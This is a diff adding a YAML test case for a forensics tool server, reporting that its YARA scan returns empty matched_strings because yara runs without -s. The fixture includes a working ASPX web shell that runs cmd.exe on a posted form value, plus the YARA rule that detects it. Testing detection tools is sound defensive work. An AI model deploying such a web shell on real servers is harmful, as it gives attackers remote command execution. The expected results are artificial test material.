@@ -1,0 +1,91 @@
+# Matrix case P2049-117: scan_files says it returns rule_name, target_file and
+# matched_strings for each match (server.py 2674-2678), but it runs
+# `yara [-r] rules target` without -s (yara_runner.py 157-164), so yara never
+# prints the strings and matched_strings is always an empty list. Here an
+# ASPX web shell matches a rule on three strings; `yara -s` on the same file
+# gives them with their offsets.
+case_id: P2049-117
+problem: P2049
+server: savvydfir-mcp
+variant: savvydfir-mcp-9ac8e47
+commit: 9ac8e47540d4826227ac8957a5c5f4caf4f6c80b
+display: definition
+level: mcp
+realism: common
+realism_ko: "YARA 규칙으로 웹 루트를 검사하는 것은 웹 셸 조사의 기본이다. 어떤 문자열이 맞았는지는 오탐을 가리는 데 늘 쓴다."
+coverage: full
+summary: "scan_files finds the ASPX web shell help.aspx with rule ASPX_Webshell_Cmd_Exec but returns matched_strings [], although the description promises the matched strings and yara -s on the same file prints three ($proc, $cmd, $req with offsets)."
+summary_ko: "YARA 검사가 웹 셸을 찾지만 `matched_strings`는 늘 빈 목록이다. 설명은 맞은 문자열을 돌려준다고 한다."
+symptom_ko: "`help.aspx`가 `ASPX_Webshell_Cmd_Exec` 규칙에 걸린다. 그런데 `matched_strings`는 `[]`다. 서버가 `yara`를 `-s` 없이 실행해서 문자열이 출력되지 않기 때문이다. 같은 파일에 `yara -s`를 쓰면 문자열 3개와 위치가 나온다."
+expected_ko: "`yara -s`로 실행해 맞은 문자열과 위치를 채워야 한다. 그러지 않는다면 설명에서 `matched_strings`를 빼야 한다."
+impact_ko: "모델은 맞은 문자열이 없다고 보고 규칙 이름만으로 판단하게 된다. 빈 목록을 보고 근거가 약한 탐지로 여길 수도 있다."
+setup_ko: "IIS 서버 웹 루트의 `aspnet_client` 폴더에 ASPX 웹 셸을 두었다. 요청 값으로 cmd.exe를 실행하는 셸이다. 문자열 3개가 모두 있어야 맞는 규칙으로 웹 루트를 재귀 검사했다."
+env:
+  FASTMCP_CHECK_FOR_UPDATES: "off"
+fixture:
+  - path: manifest.json
+    text: |
+      {
+        "case_id": "IR-2024-0304-WEB01",
+        "mode": "blind",
+        "investigation_goal": "IIS server WEB01 ran cmd.exe under w3wp.exe on 2024-03-04. Find the web shell and what it was used for.",
+        "disk_images": [],
+        "memory_dumps": [],
+        "known_iocs": [],
+        "max_iterations": 4
+      }
+  - path: WEB01/inetpub/wwwroot/aspnet_client/system_web/help.aspx
+    # An ASPX web shell: runs cmd.exe /c with the "q" form field.
+    text: |
+      <%@ Page Language="C#" %>
+      <%@ Import Namespace="System.Diagnostics" %>
+      <script runat="server">
+      void Page_Load(object sender, EventArgs e) {
+          string c = Request.Form["q"];
+          if (!string.IsNullOrEmpty(c)) {
+              var p = new System.Diagnostics.Process();
+              p.StartInfo.FileName = "cmd.exe";
+              p.StartInfo.Arguments = "/c " + c;
+              p.StartInfo.UseShellExecute = false;
+              p.StartInfo.RedirectStandardOutput = true;
+              p.Start();
+              Response.Write("<pre>" + Server.HtmlEncode(p.StandardOutput.ReadToEnd()) + "</pre>");
+          }
+      }
+      </script>
+  - path: WEB01/inetpub/wwwroot/default.htm
+    text: |
+      <html><head><title>IIS Windows Server</title></head><body><img src="iisstart.png" alt="IIS"></body></html>
+  - path: rules/webshell.yar
+    text: |
+      rule ASPX_Webshell_Cmd_Exec
+      {
+          meta:
+              description = "ASPX web shell that runs cmd.exe from a request parameter"
+              author = "IR team"
+              date = "2024-03-04"
+          strings:
+              $proc = "System.Diagnostics.Process" ascii
+              $cmd = "cmd.exe" ascii nocase
+              $req = "Request.Form[" ascii
+          condition:
+              all of them
+      }
+steps:
+  - tool: start_investigation
+    note_ko: "사건 시작"
+    args:
+      manifest_path: ${EVIDENCE}/manifest.json
+  - tool: scan_files
+    note_ko: "결함 호출: 웹 루트 YARA 검사"
+    args:
+      rules_path: ${EVIDENCE}/rules/webshell.yar
+      target_path: ${EVIDENCE}/WEB01/inetpub/wwwroot
+      recursive: true
+expect:
+  - step: 2
+    note_ko: "웹 셸이 규칙에 걸린다"
+    contains: "ASPX_Webshell_Cmd_Exec"
+  - step: 2
+    note_ko: "`matched_strings`가 빈 목록이다"
+    regex: '"matched_strings": ?\[\]'
